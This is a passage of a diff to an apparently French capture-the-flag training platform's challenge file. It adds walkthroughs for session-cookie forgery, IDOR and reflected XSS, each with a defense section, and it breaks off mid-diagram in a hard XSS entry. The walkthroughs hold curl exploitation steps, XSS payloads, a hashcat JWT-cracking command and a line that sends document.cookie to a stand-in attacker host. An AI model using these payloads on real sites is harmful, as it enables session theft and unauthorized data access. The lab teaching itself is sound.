@@ -2,23 +2,41 @@
   "categories": {
     "injection": {
       "label": "Injection",
-      "color": "#E8A33D"
+      "color": "#C98A2C",
+      "icon": "🧪"
     },
     "acces": {
       "label": "Accès & réseau",
-      "color": "#5C9EC9"
+      "color": "#7FAE9C",
+      "icon": "🗝️"
     },
     "auth": {
       "label": "Authentification",
-      "color": "#9C8FD1"
+      "color": "#A97BC9",
+      "icon": "🛡️"
+    }
+  },
+  "difficulty": {
+    "facile": {
+      "label": "Facile",
+      "color": "#7A9B5C"
+    },
+    "normal": {
+      "label": "Normal",
+      "color": "#C98A2C"
+    },
+    "difficile": {
+      "label": "Difficile",
+      "color": "#B4432F"
     }
   },
   "postes": [
     {
       "id": "sqli",
       "category": "injection",
-      "attack": "SQLi — In-Band",
-      "app": "La boutique bavarde",
+      "attack": "Injection SQL — In-Band",
+      "difficulty": "normal",
+      "app": "L'Échoppe Bavarde",
       "tagline": "Un formulaire de connexion qui répète tout ce qu'on lui dit.",
       "port": 5001,
       "points": 100,
@@ -66,8 +84,9 @@
     {
       "id": "sqli-blind-bool",
       "category": "injection",
-      "attack": "SQLi — Blind Boolean-Based",
-      "app": "Le Configurateur",
+      "attack": "Injection SQL — Blind Booléenne",
+      "difficulty": "normal",
+      "app": "Le Forgeron Silencieux",
       "tagline": "Jamais d'erreur, jamais de contenu — juste Disponible ou Indisponible.",
       "port": 5009,
       "points": 150,
@@ -121,8 +140,9 @@
     {
       "id": "sqli-blind-time",
       "category": "injection",
-      "attack": "SQLi — Blind Time-Based",
-      "app": "Vérificateur de coupon",
+      "attack": "Injection SQL — Blind Temporelle",
+      "difficulty": "normal",
+      "app": "Le Sablier de l'Alchimiste",
       "tagline": "Réponse toujours identique — seul le délai parle.",
       "port": 5010,
       "points": 200,
@@ -177,7 +197,8 @@
       "id": "sqli-nosql",
       "category": "injection",
       "attack": "Injection NoSQL",
-      "app": "API nouvelle génération",
+      "difficulty": "normal",
+      "app": "Le Grimoire Sans Loi",
       "tagline": "MongoDB : envoie un objet là où on attendait une chaîne.",
       "port": 5011,
       "points": 150,
@@ -231,8 +252,9 @@
     {
       "id": "xss",
       "category": "injection",
-      "attack": "Cross-Site Scripting",
-      "app": "SecurePaste",
+      "attack": "Cross-Site Scripting (XSS)",
+      "difficulty": "normal",
+      "app": "Le Parchemin Partagé",
       "tagline": "Un pastebin qui exécute ce qu'on y colle.",
       "port": 5002,
       "points": 150,
@@ -292,8 +314,9 @@
     {
       "id": "cmdi",
       "category": "injection",
-      "attack": "Injection de commande",
-      "app": "Ping Checker",
+      "attack": "Injection de Commande",
+      "difficulty": "normal",
+      "app": "Le Page aux Ordres",
       "tagline": "Un outil de diagnostic réseau qui diagnostique trop bien.",
       "port": 5003,
       "points": 150,
@@ -347,8 +370,9 @@
     {
       "id": "lfi",
       "category": "acces",
-      "attack": "Path Traversal / LFI",
-      "app": "Portail de documentation",
+      "attack": "Inclusion de Fichier Local (LFI)",
+      "difficulty": "normal",
+      "app": "La Bibliothèque Interdite",
       "tagline": "Des pages statiques, et tout ce qui se trouve derrière.",
       "port": 5004,
       "points": 100,
@@ -402,8 +426,9 @@
     {
       "id": "ssrf",
       "category": "acces",
-      "attack": "SSRF",
-      "app": "Aperçu de lien",
+      "attack": "SSRF (Server-Side Request Forgery)",
+      "difficulty": "normal",
+      "app": "Le Héraut Naïf",
       "tagline": "Le serveur va chercher à votre place, partout où vous voulez.",
       "port": 5005,
       "points": 200,
@@ -456,8 +481,9 @@
     {
       "id": "idor",
       "category": "acces",
-      "attack": "IDOR",
-      "app": "Réseau Pro",
+      "attack": "IDOR (Référence Directe Non Sécurisée)",
+      "difficulty": "normal",
+      "app": "Le Coffre du Voisin",
       "tagline": "Votre profil, et celui de n'importe qui d'autre.",
       "port": 5006,
       "points": 100,
@@ -509,8 +535,9 @@
     {
       "id": "bruteforce",
       "category": "auth",
-      "attack": "Brute force d'authentification",
-      "app": "Intranet",
+      "attack": "Brute Force d'Authentification",
+      "difficulty": "normal",
+      "app": "La Porte sans Verrou",
       "tagline": "Aucune limite de tentatives. Aucune.",
       "port": 5007,
       "points": 100,
@@ -562,8 +589,9 @@
     {
       "id": "session",
       "category": "auth",
-      "attack": "Attaques de session",
-      "app": "Cookie maison",
+      "attack": "Attaque de Session",
+      "difficulty": "normal",
+      "app": "Le Sceau Falsifiable",
       "tagline": "Un rôle stocké côté client, et personne pour le vérifier.",
       "port": 5008,
       "points": 150,
@@ -617,6 +645,454 @@
       "flagHash": "29bee1ad8f94a1d000f77e2da65ad946d1f894d7cd1595118df8cad0b3e3d1c8",
       "html": "<p>Challenge cible : <strong>http://localhost:5008/</strong> (cookie maison). Compte de test : <code>alice / alicepass123</code>.</p>\n<h2>Résumé</h2>\n<p>Après connexion, le serveur pose un cookie <code>token</code> qui est juste du JSON encodé en base64 (<code>{\"user\": \"alice\", \"role\": \"user\"}</code>), <strong>sans aucune signature cryptographique</strong>. Le serveur fait confiance à ce que le cookie dit, tel qu'il arrive. Si rien ne garantit son intégrité, le client (toi) peut le modifier — l'encodage n'est pas du chiffrement, juste une représentation.</p>\n<h2>Sous-types</h2>\n<h3>Tampering de cookie non signé</h3>\n<p>Le serveur stocke des données d'autorisation dans un cookie lisible et modifiable par le client, sans aucun mécanisme pour détecter une altération — exactement ce challenge. Décoder, modifier, réencoder suffit.</p>\n<h3>Vol de session (hijacking)</h3>\n<p>Au lieu de forger un token, on vole celui d'une victime légitime (via XSS, un réseau non chiffré, un log qui fuite) et on le rejoue tel quel pour emprunter son identité — pas besoin de le comprendre ni de le modifier.</p>\n<h3>Fixation de session</h3>\n<p>Le serveur accepte un identifiant de session fourni par l'attaquant AVANT l'authentification. L'attaquant piège la victime pour qu'elle se connecte avec cet id déjà connu de lui, puis l'utilise après coup — la victime s'authentifie, mais dans \"la session de l'attaquant\".</p>\n<h3>JWT alg=none / confusion d'algorithme</h3>\n<p>Spécifique aux JWT signés : certaines bibliothèques mal configurées acceptent un token dont l'en-tête annonce <code>\"alg\":\"none\"</code>, sans signature à vérifier. Variante : confusion RS256 ↔ HS256 quand le serveur vérifie les deux types avec la même clé.</p>\n<h3>Secret JWT faible</h3>\n<p>Le token EST signé (HS256), mais avec une clé secrète trop simple ou devinable — on la retrouve hors-ligne par brute force (<code>hashcat</code>), puis on signe n'importe quel faux token avec.</p>\n<h2>1. Lire son propre cookie</h2>\n<p>Après connexion, regarde la valeur du cookie <code>token</code> (onglet \"Application/Storage\" du navigateur, ou) :</p>\n<pre><code class=\"language-bash\">curl -s -c cookies.txt http://localhost:5008/ -d &quot;username=alice&quot; -d &quot;password=alicepass123&quot;\ngrep token cookies.txt\n</code></pre>\n<p>Décoder (c'est du base64url) :</p>\n<pre><code class=\"language-bash\">TOKEN=&quot;&lt;valeur_du_cookie&gt;&quot;\npython3 -c &quot;import base64,sys;print(base64.urlsafe_b64decode(sys.argv[1]))&quot; &quot;$TOKEN&quot;\n# -&gt; b'{&quot;user&quot;: &quot;alice&quot;, &quot;role&quot;: &quot;user&quot;}'\n</code></pre>\n<h2>2. Modifier et réencoder — devenir admin</h2>\n<pre><code class=\"language-bash\">python3 -c &quot;\nimport base64, json\npayload = json.dumps({'user': 'alice', 'role': 'admin'}).encode()\nprint(base64.urlsafe_b64encode(payload).decode())\n&quot;\n</code></pre>\n<p>Réutiliser ce nouveau cookie :</p>\n<pre><code class=\"language-bash\">curl -s -b &quot;token=&lt;NOUVEAU_TOKEN&gt;&quot; http://localhost:5008/admin\n</code></pre>\n<p>Le flag apparaît : le serveur n'a aucun moyen de savoir que tu as trafiqué le cookie, puisqu'il n'y a pas de signature à vérifier.</p>\n<h2>3. Pourquoi un vrai cookie de session doit être signé</h2>\n<p>Un cookie signé (ex: Flask <code>session</code> standard, JWT signé en HS256/RS256) ajoute une signature calculée avec une clé secrète connue seulement du serveur. Modifier le contenu change le contenu signé, donc la signature ne correspond plus → le serveur rejette. <strong>Signer, ce n'est pas chiffrer</strong> : les données restent lisibles (base64 n'est pas du chiffrement), seule la modification est détectée.</p>\n<h2>4. Attaques classiques sur de vrais tokens signés (connaissances générales, pas ce challenge)</h2>\n<pre><code class=\"language-bash\"># JWT avec alg=none : certaines libs mal configurées acceptent un JWT sans signature\n# si on change l'en-tête alg en &quot;none&quot; et qu'on retire la signature.\n\n# JWT avec clé faible : si le secret HS256 est devinable/faible, on peut forger\n# n'importe quel token en bruteforçant le secret.\nhashcat -m 16500 jwt.txt wordlist.txt\n\n# Confusion d'algorithme RS256 -&gt; HS256 : si le serveur accepte les deux et utilise\n# la même clé pour vérifier, on peut parfois signer un faux token HS256 avec la\n# clé PUBLIQUE RS256 (qui, elle, est connue de tous).\n\n# Outils\njwt_tool.py &lt;token&gt; -T                 # explorer/modifier un JWT interactivement\n</code></pre>\n<h2>5. Session fixation / prédiction d'id (autre famille, connaissances générales)</h2>\n<p>Si l'id de session est prévisible (compteur, hash d'infos connues comme l'email+date), on peut parfois <strong>calculer</strong> l'id de session d'un autre utilisateur plutôt que le voler. Ou si le serveur accepte un id de session fourni par l'attaquant avant la connexion (fixation), on peut piéger la victime pour qu'elle se connecte avec CET id, que l'attaquant connaît déjà.</p>",
       "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li>Toute donnée d'autorisation côté client doit être <strong>signée</strong> — la correction du challenge serait d'utiliser les sessions Flask standard plutôt qu'un cookie maison :</li>\n</ul>\n<pre><code class=\"language-python\">from flask import session\napp.secret_key = os.environ[&quot;SECRET_KEY&quot;]  # fort, et JAMAIS codé en dur\nsession[&quot;user&quot;] = username\nsession[&quot;role&quot;] = &quot;user&quot;  # Flask signe automatiquement tout le contenu de session[]\n</code></pre>\n<ul>\n<li>Ou mieux, une session opaque : seul un identifiant aléatoire part côté client, toutes les données (dont le rôle) restent en base/redis côté serveur — même une signature cassée ne révèle rien.</li>\n<li>Ne jamais faire confiance à un champ <code>\"role\"</code>/<code>\"admin\"</code> venant du client sans vérification serveur indépendante, signature ou pas.</li>\n<li>Cookies <code>HttpOnly</code> (bloque le vol via JS/XSS) + <code>Secure</code> (jamais en clair) + <code>SameSite=Strict/Lax</code> (limite le rejeu cross-site).</li>\n<li>Pour les JWT : forcer l'algorithme attendu explicitement à la vérification (jamais laisser le token dicter son propre <code>alg</code>), secret long et aléatoire, rotation régulière.</li>\n</ul>"
+    },
+    {
+      "id": "idor-easy",
+      "category": "acces",
+      "attack": "IDOR (Référence Directe Non Sécurisée)",
+      "difficulty": "facile",
+      "app": "Les Reçus du Marchand",
+      "tagline": "Aucune authentification, aucune vérification : juste un numéro à deviner.",
+      "port": 5012,
+      "points": 75,
+      "course": "06b-idor-facile.md",
+      "diagram": {
+        "actors": [
+          "Attaquant",
+          "Les Reçus du Marchand"
+        ],
+        "steps": [
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "commande passée -> reçu /recu/5"
+          },
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "GET /recu/1 (numéro au hasard)",
+            "bad": true
+          },
+          {
+            "type": "note",
+            "at": 1,
+            "label": "aucune session, aucune vérification -> IDOR pur",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "reçu #1 renvoyé, flag inclus",
+            "bad": true
+          }
+        ]
+      },
+      "flagHash": "668dad31ee588245856091e214f0e3ed5fd8b10627146752f84a7efbf157a1a6",
+      "html": "<p>Challenge cible : <strong>http://localhost:5012/</strong>. Aucun compte, aucun mot de passe — ce site n'a même\npas de notion d'utilisateur connecté.</p>\n<h2>Résumé</h2>\n<p>C'est la forme la plus simple d'IDOR qui existe : une ressource (ici un reçu de commande) est\naccessible par un identifiant numérique, et <strong>absolument rien</strong> — ni session, ni cookie, ni clé\nAPI — ne protège son accès. Si tu connais ou devines l'id, tu lis la ressource. Pas besoin de\ncontourner une vérification : il n'y en a aucune à contourner.</p>\n<h2>Sous-types</h2>\n<h3>IDOR sans authentification (ce challenge)</h3>\n<p>Le cas le plus extrême : la ressource est protégée par la seule difficulté à deviner son\nidentifiant (\"security through obscurity\"). Dès qu'un numéro fuite (dans un email, un lien\npartagé, ou simplement par énumération), l'objet est entièrement exposé.</p>\n<h3>IDOR avec authentification (voir <code>courses/06-idor.md</code>)</h3>\n<p>Version plus réaliste : il faut être connecté, mais le serveur ne vérifie pas que l'objet demandé\nt'appartient. C'est le poste \"Le Coffre du Voisin\".</p>\n<h2>1. Observer le fonctionnement normal</h2>\n<pre><code class=\"language-bash\">curl -s http://localhost:5012/ -d &quot;client=Test&amp;items=1x Pomme&quot; | grep -o '/recu/[0-9]*'\n</code></pre>\n<p>Le site te renvoie un lien vers TON reçu, par exemple <code>/recu/5</code>. Rien ne t'empêche de visiter un\nautre numéro.</p>\n<h2>2. Énumérer les reçus existants</h2>\n<pre><code class=\"language-bash\">for i in $(seq 1 10); do\n  echo &quot;=== reçu $i ===&quot;\n  curl -s &quot;http://localhost:5012/recu/$i&quot;\n  echo\ndone\n</code></pre>\n<p>Le reçu <code>#1</code> est le tout premier jamais créé — souvent un reçu de test oublié par l'équipe qui a\nmis le site en ligne. Regarde ce qu'il contient.</p>\n<h2>3. robots.txt confirme le problème</h2>\n<pre><code class=\"language-bash\">curl -s http://localhost:5012/robots.txt\n</code></pre>\n<p>Une entrée <code>Disallow: /recu/1</code> révèle, sans le vouloir, que ce chemin précis existe et que\nquelqu'un préférerait qu'il ne soit pas indexé par les moteurs de recherche — un signal classique\nqu'il contient quelque chose de sensible.</p>\n<h2>4. Pourquoi c'est si répandu en vrai</h2>\n<p>Beaucoup de services pensent (à tort) qu'un identifiant \"difficile à deviner\" ou simplement non\npublic suffit comme protection :</p>\n<ul>\n<li>Liens de partage de documents (<code>/doc/482910</code>) sans vérification de propriétaire.</li>\n<li>Factures ou bons de commande envoyés par email avec un lien direct, jamais révoqué.</li>\n<li>Exports PDF générés à la demande, numérotés séquentiellement.</li>\n</ul>\n<p>Dans tous ces cas, le réflexe à avoir en tant qu'attaquant : <strong>si tu vois un numéro dans une URL,\nessaie de le changer.</strong></p>",
+      "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li>La règle d'or : toute ressource qui n'est pas publique par nature doit être protégée par une\n  <strong>authentification</strong> ET une <strong>autorisation</strong> (vérifier que le demandeur a le droit sur CET\n  objet précis), jamais par la seule discrétion de son identifiant.</li>\n<li>Correction minimale pour ce challenge : exiger une connexion, associer chaque reçu à un\n  propriétaire, et vérifier <code>reçu.owner == session[\"user\"]</code> avant de le renvoyer :</li>\n</ul>\n<pre><code class=\"language-python\">@app.route(&quot;/recu/&lt;int:rid&gt;&quot;)\ndef receipt(rid):\n    if &quot;user&quot; not in session:\n        return &quot;Connexion requise&quot;, 401\n    r = RECEIPTS.get(rid)\n    if not r or r[&quot;owner&quot;] != session[&quot;user&quot;]:\n        return &quot;Accès refusé&quot;, 403\n    return render_template_string(RECEIPT_PAGE, id=rid, r=r)\n</code></pre>\n<ul>\n<li>Un identifiant non devinable (UUID) réduit le risque d'énumération, mais ne remplace jamais un\n  vrai contrôle d'accès — voir le poste \"Le Registre du Chancelier\" pour la nuance.</li>\n</ul>"
+    },
+    {
+      "id": "idor-hard",
+      "category": "acces",
+      "attack": "IDOR (Référence Directe Non Sécurisée)",
+      "difficulty": "difficile",
+      "app": "Le Registre du Chancelier",
+      "tagline": "Un UUID imprévisible, mais une route de lecture qui oublie de vérifier le propriétaire.",
+      "port": 5013,
+      "points": 250,
+      "course": "06c-idor-difficile.md",
+      "diagram": {
+        "actors": [
+          "Attaquant (Alice)",
+          "Le Registre du Chancelier"
+        ],
+        "steps": [
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "GET /api/annuaire?nom=chancelier (public, sans auth)"
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "uuid interne du Chancelier renvoyé",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "GET /api/registre/<uuid> avec le JWT d'Alice",
+            "bad": true
+          },
+          {
+            "type": "note",
+            "at": 1,
+            "label": "vérifie le JWT, jamais la propriété",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "dossier complet du Chancelier, flag inclus",
+            "bad": true
+          }
+        ]
+      },
+      "flagHash": "33e1f4c31bb1e9ffc480f5024339a7da26388f2ce0eab3e3baf70da7c9096c44",
+      "html": "<p>Challenge cible : <strong>http://localhost:5013/</strong>. Comptes de test : <code>Alice la Marchande /\nalicepass123</code>, <code>Bob le Forgeron / bobpass123</code>. API JSON uniquement.</p>\n<h2>Résumé</h2>\n<p>Ici, l'identifiant n'est <strong>pas devinable</strong> : c'est un UUID (ex: <code>386b4984-680d-449a-8981-...</code>),\nimpossible à énumérer par force brute. Mais un IDOR ne dépend jamais de la difficulté à deviner\nl'identifiant — seulement de l'absence de vérification d'autorisation. Ce challenge montre le\nscénario réaliste complet : (1) une fuite d'identifiant ailleurs dans l'application, (2) une route\nde lecture qui vérifie l'authentification mais pas la propriété.</p>\n<h2>Sous-types</h2>\n<h3>BOLA avec identifiant non énumérable</h3>\n<p>Contrairement à IDOR \"facile\" où l'id se devine, ici il faut d'abord <strong>l'obtenir</strong> via une autre\nfonctionnalité qui le fuite — exactement comme dans un vrai audit : l'UUID voyage souvent plus\nqu'on ne le pense (export, recherche, journal, email, requête voisine).</p>\n<h3>Protection incohérente entre les routes (le vrai piège)</h3>\n<p>Le point le plus important de ce challenge : <strong>la route d'écriture (PATCH) vérifie correctement la\npropriété</strong>, mais <strong>la route de lecture (GET) l'a oubliée</strong>. C'est l'un des schémas de bug les plus\nfréquents en audit d'API réelles : l'équipe sécurise l'action \"dangereuse\" (modifier/supprimer) et\noublie que la lecture seule peut déjà tout exposer.</p>\n<h2>1. Se connecter et regarder son propre dossier</h2>\n<pre><code class=\"language-bash\">curl -s http://localhost:5013/api/login -H &quot;Content-Type: application/json&quot; \\\n  -d '{&quot;nom&quot;:&quot;Alice la Marchande&quot;,&quot;password&quot;:&quot;alicepass123&quot;}'\n</code></pre>\n<p>Récupère le <code>token</code> et l'<code>uuid</code> renvoyés, puis consulte ton propre dossier :</p>\n<pre><code class=\"language-bash\">TOKEN=&quot;colle_le_token_ici&quot;\nMY_UUID=&quot;colle_ton_uuid_ici&quot;\ncurl -s &quot;http://localhost:5013/api/registre/$MY_UUID&quot; -H &quot;Authorization: Bearer $TOKEN&quot;\n</code></pre>\n<p>Ça fonctionne normalement — rien d'anormal pour l'instant.</p>\n<h2>2. Chercher une fuite d'UUID ailleurs dans l'appli</h2>\n<p>L'application expose un \"annuaire public\" — pense à le tester, <strong>sans même être connecté</strong> :</p>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5013/api/annuaire?nom=chancelier&quot;\n</code></pre>\n<p>Cette route ne devrait renvoyer qu'un nom et un rôle (c'est un annuaire public, après tout) — mais\nelle renvoie aussi l'<code>uuid</code> interne du Chancelier. Fuite n°1 : un identifiant interne exposé par\nune fonctionnalité qui n'avait aucune raison de le faire.</p>\n<h2>3. Exploiter l'IDOR sur la route de lecture</h2>\n<p>Avec TON token (celui d'Alice, un simple citoyen) et l'UUID du Chancelier récupéré à l'étape 2 :</p>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5013/api/registre/&lt;uuid_du_chancelier&gt;&quot; \\\n  -H &quot;Authorization: Bearer $TOKEN&quot;\n</code></pre>\n<p>La route vérifie que le jeton est valide, mais jamais que <code>uuid_du_chancelier</code> appartient bien au\nporteur du jeton. Le dossier complet du Chancelier sort, flag inclus dans <code>notes_privees</code>.</p>\n<h2>4. Vérifier que l'écriture, elle, est bien protégée</h2>\n<pre><code class=\"language-bash\">curl -s -X PATCH &quot;http://localhost:5013/api/registre/&lt;uuid_du_chancelier&gt;&quot; \\\n  -H &quot;Authorization: Bearer $TOKEN&quot; -H &quot;Content-Type: application/json&quot; \\\n  -d '{&quot;notes_privees&quot;:&quot;test&quot;}'\n# -&gt; 403 : cette route-là vérifie correctement la propriété\n</code></pre>\n<p>Note la différence : <strong>403</strong> ici (autorisation refusée) contre <strong>200</strong> sur la lecture au-dessus —\nla même application, deux routes qui touchent la même ressource, deux niveaux de protection\ndifférents. C'est exactement le genre d'incohérence qu'un audit méthodique (tester CHAQUE méthode\nHTTP sur CHAQUE route, pas seulement celles qui semblent \"sensibles\") permet de détecter.</p>\n<h2>5. Où chercher ce genre de fuite d'identifiant en vrai</h2>\n<ul>\n<li>Une recherche/annuaire qui renvoie plus de champs que nécessaire (over-fetching d'API).</li>\n<li>Des identifiants réutilisés entre plusieurs endpoints (le même UUID apparaît dans un export CSV,\n  une URL de notification, un en-tête de réponse de débogage...).</li>\n<li>Des messages d'erreur qui révèlent l'id d'un objet voisin (\"l'id 42 existe mais 41 n'existe pas\"\n  implique l'existence d'une séquence ou d'un schéma).</li>\n<li>Le DOM d'une page HTML qui embarque des id \"cachés\" dans des attributs <code>data-*</code> ou du JSON inline.</li>\n</ul>",
+      "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li>Chaque route qui accède à un objet doit répéter la vérification de propriété — <strong>y compris, et\n  surtout, les routes de lecture seule</strong>, qui semblent \"sans danger\" mais exposent les données :</li>\n</ul>\n<pre><code class=\"language-python\">@app.route(&quot;/api/registre/&lt;cid&gt;&quot;)\ndef get_registre(cid):\n    citizen = current_citizen()\n    if not citizen:\n        return jsonify({&quot;error&quot;: &quot;jeton manquant ou invalide&quot;}), 401\n    target = CITIZENS.get(cid)\n    if not target:\n        return jsonify({&quot;error&quot;: &quot;dossier introuvable&quot;}), 404\n    if citizen[&quot;uuid&quot;] != target[&quot;uuid&quot;] and citizen[&quot;role&quot;] != &quot;chancelier&quot;:\n        return jsonify({&quot;error&quot;: &quot;accès refusé&quot;}), 403\n    return jsonify({...})\n</code></pre>\n<ul>\n<li>Centraliser cette vérification dans une fonction ou un décorateur partagé par TOUTES les routes\n  qui touchent un objet (GET, PATCH, DELETE...), pour qu'une nouvelle route en hérite\n  automatiquement au lieu de devoir y penser à chaque fois.</li>\n<li>Auditer systématiquement chaque endpoint avec chaque méthode HTTP, pas seulement celles qui\n  \"semblent\" dangereuses — l'outil \"Autorize\" de Burp (déjà mentionné dans <code>courses/06-idor.md</code>)\n  fait justement cette vérification automatiquement, méthode par méthode.</li>\n<li>Ne jamais renvoyer un identifiant interne (UUID, clé primaire) dans une réponse publique sans\n  avoir vérifié qu'aucune donnée sensible n'y est indirectement reliée.</li>\n</ul>"
+    },
+    {
+      "id": "xss-easy",
+      "category": "injection",
+      "attack": "Cross-Site Scripting (XSS)",
+      "difficulty": "facile",
+      "app": "Le Tableau d'Annonces",
+      "tagline": "Un champ de recherche qui répète tout ce qu'on lui envoie, sans jamais l'échapper.",
+      "port": 5014,
+      "points": 75,
+      "course": "02b-xss-facile.md",
+      "diagram": {
+        "actors": [
+          "Attaquant",
+          "Le Tableau d'Annonces"
+        ],
+        "steps": [
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "GET /?msg=<script>alert(1)</script>",
+            "bad": true
+          },
+          {
+            "type": "note",
+            "at": 1,
+            "label": "msg inséré dans le HTML sans échappement",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 0,
+            "label": "page renvoyée, script intact",
+            "bad": true
+          },
+          {
+            "type": "note",
+            "at": 0,
+            "label": "le navigateur exécute le script",
+            "bad": true
+          }
+        ]
+      },
+      "flagHash": "94b78fa11a98a2611512c338b7346ddc703b6e5accaa95350ebb97123a4aaeef",
+      "html": "<p>Challenge cible : <strong>http://localhost:5014/</strong>. Aucun compte, aucun bot — tu es ton propre \"victime\"\nsur ce poste.</p>\n<h2>Résumé</h2>\n<p>Une XSS réfléchie se produit quand une application renvoie, dans sa réponse HTML, une donnée\nfournie par la requête (paramètre d'URL, champ de formulaire GET...) <strong>sans l'échapper</strong>. Le\nscript ne vit nulle part sur le serveur : il n'existe que dans le lien que tu construis, et ne\ns'exécute que chez quiconque clique dessus (toi y compris, pour comprendre le principe).</p>\n<h2>Sous-types</h2>\n<h3>Réfléchie (ce challenge)</h3>\n<p>Le payload vit entièrement dans l'URL (ou les paramètres de la requête). Il faut faire cliquer la\nvictime sur un lien piégé pour que son navigateur l'exécute. Rien n'est stocké côté serveur.</p>\n<h3>Stockée (voir \"Le Parchemin Partagé\" et sa variante Difficile)</h3>\n<p>Le payload est enregistré côté serveur (un commentaire, un paste, un profil...) et s'exécute pour\n<strong>chaque</strong> visiteur qui consulte la page, sans qu'un lien spécial soit nécessaire — plus dangereux\ncar plus discret et plus large.</p>\n<h3>DOM-based (connaissance générale)</h3>\n<p>Le payload n'est jamais vu par le serveur : du JavaScript côté client lit une donnée dangereuse\n(<code>location.hash</code>, <code>document.referrer</code>...) et l'insère dans le DOM via une fonction dangereuse\n(<code>innerHTML</code>, <code>document.write</code>) sans jamais faire de requête serveur avec le payload complet.</p>\n<h2>Comment ça marche ici</h2>\n<p>Le serveur fait l'équivalent de :</p>\n<pre><code class=\"language-python\">return &quot;&lt;p&gt;Résultat de recherche pour : &quot; + msg + &quot;&lt;/p&gt;&quot;\n</code></pre>\n<p><code>msg</code> vient directement de <code>?msg=...</code> dans l'URL, et n'est <strong>jamais échappé</strong> (pas de\n<code>html.escape()</code>, pas d'autoescaping de template). Tout ce que tu mets dans <code>msg</code> devient du HTML\nlittéral dans la page.</p>\n<h2>1. Confirmer la réflexion</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5014/?msg=bonjour&quot;\n</code></pre>\n<p>Le mot \"bonjour\" apparaît tel quel dans le HTML renvoyé — normal jusqu'ici.</p>\n<h2>2. Casser le contexte HTML</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5014/?msg=&lt;b&gt;test&lt;/b&gt;&quot;\n</code></pre>\n<p>Le <code>&lt;b&gt;</code> n'est pas affiché comme texte (\"&lt;b&gt;\") mais interprété comme une vraie balise HTML\n(le mot \"test\" apparaîtrait en gras dans un navigateur). C'est la preuve que l'échappement\nn'existe pas.</p>\n<h2>3. Injecter du JavaScript</h2>\n<pre><code class=\"language-bash\">curl -s &quot;http://localhost:5014/?msg=&lt;script&gt;alert(document.domain)&lt;/script&gt;&quot;\n</code></pre>\n<p>Ouvre cette URL dans un navigateur : une alerte apparaît. En conditions réelles, ce script\nexécuterait n'importe quoi avec les privilèges de la page — typiquement, voler le cookie de\nsession d'un visiteur piégé et l'envoyer vers un serveur contrôlé par l'attaquant :</p>\n<pre><code class=\"language-html\">&lt;script&gt;fetch('http://attaquant.exemple/collect?c=' + document.cookie)&lt;/script&gt;\n</code></pre>\n<p>(sur ce challenge, le but est juste de prouver l'exécution — pas de voler un vrai cookie, c'est le\nrôle du poste \"Le Conseil Sous Scellés\", qui utilise un vrai bot admin.)</p>\n<h2>4. Un gestionnaire d'événement marche aussi, sans balise <code>&lt;script&gt;</code></h2>\n<p>Si un filtre bloquait un jour le mot <code>script</code> (pas le cas ici), d'autres vecteurs produisent le\nmême résultat :</p>\n<pre><code>&lt;img src=x onerror=alert(1)&gt;\n&lt;svg onload=alert(1)&gt;\n&lt;body onload=alert(1)&gt;\n</code></pre>\n<p>Tous ces payloads déclenchent du JavaScript sans jamais écrire le mot \"script\".</p>\n<h2>5. Pourquoi un lien, et pas juste \"exécuter dans sa propre console\" ?</h2>\n<p>La distinction est importante : taper du JavaScript dans la console de son propre navigateur\nn'exploite rien — c'est toi qui parles à toi-même. Une XSS réfléchie n'a de valeur offensive que\nsi elle s'exécute <strong>pour quelqu'un d'autre</strong> : l'attaque réelle consiste à envoyer le lien piégé\n(souvent raccourci ou caché dans un bouton \"cliquez ici\") à une victime, dont le navigateur\nexécutera le script avec SES cookies et SA session, pas ceux de l'attaquant.</p>",
+      "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li>Échapper systématiquement toute donnée utilisateur avant de l'insérer dans du HTML — dans Flask,\n  utiliser <code>render_template()</code> avec Jinja2 (autoescaping activé par défaut), jamais de\n  concaténation de chaînes brute :</li>\n</ul>\n<pre><code class=\"language-python\">from flask import render_template_string\n# Jinja2 échappe automatiquement {{ msg }} -&gt; &amp;lt;script&amp;gt;...\nreturn render_template_string(&quot;&lt;p&gt;Résultat : {{ msg }}&lt;/p&gt;&quot;, msg=msg)\n</code></pre>\n<ul>\n<li>Pour du contenu qui doit rester du HTML riche (rare), utiliser une bibliothèque de\n  sanitization dédiée (ex: <code>bleach</code> en Python) avec une liste blanche stricte de balises.</li>\n<li>Ajouter un en-tête <code>Content-Security-Policy</code> restrictif (<code>script-src 'self'</code>) comme filet de\n  sécurité supplémentaire — voir le poste \"Le Conseil Sous Scellés\" pour creuser ce point.</li>\n<li>Cookies de session en <code>HttpOnly</code> pour qu'ils restent inaccessibles même si une XSS passe malgré\n  tout entre les mailles du filet.</li>\n</ul>"
+    },
+    {
+      "id": "xss-hard",
+      "category": "injection",
+      "attack": "Cross-Site Scripting (XSS)",
+      "difficulty": "difficile",
+      "app": "Le Conseil Sous Scellés",
+      "tagline": "Une liste noire, une CSP affichée — et ni l'une ni l'autre ne bloque vraiment.",
+      "port": 5015,
+      "points": 300,
+      "course": "02c-xss-difficile.md",
+      "diagram": {
+        "actors": [
+          "Attaquant",
+          "Le Conseil Sous Scellés",
+          "Bot conseiller"
+        ],
+        "steps": [
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "pétition avec <input autofocus onfocus=...>",
+            "bad": true
+          },
+          {
+            "type": "arrow",
+            "from": 0,
+            "to": 1,
+            "label": "transmet la pétition au Conseil"
+          },
+          {
+            "type": "arrow",
+            "from": 1,
+            "to": 2,
